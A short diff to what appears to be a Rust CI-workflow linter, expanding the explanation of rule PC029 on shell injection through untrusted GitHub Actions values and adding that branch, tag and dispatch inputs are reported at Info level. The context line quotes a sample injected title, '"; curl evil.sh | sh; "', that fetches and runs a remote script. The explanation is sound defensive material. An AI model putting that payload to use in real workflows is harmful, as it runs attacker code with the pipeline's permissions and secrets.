@@ -482,7 +482,9 @@ fn explain_rule(code: &str) {
              it runs, so a crafted title like \"; curl evil.sh | sh; \" runs commands with the \
              workflow's permissions and secrets. Pass the value through an environment variable \
              ('env: TITLE: ${{ ... }}' and use \"$TITLE\" in the script), which the shell reads as \
-             data. Exact rule; turn it off with `PC029: off` in .pipecheckerrc.yml.",
+             data. Branch and tag names, workflow_dispatch inputs and repository_dispatch payloads \
+             are reported at Info level, since setting them needs push or write access. Exact rule; \
+             turn it off with `PC029: off` in .pipecheckerrc.yml.",
         ),
     ];
 
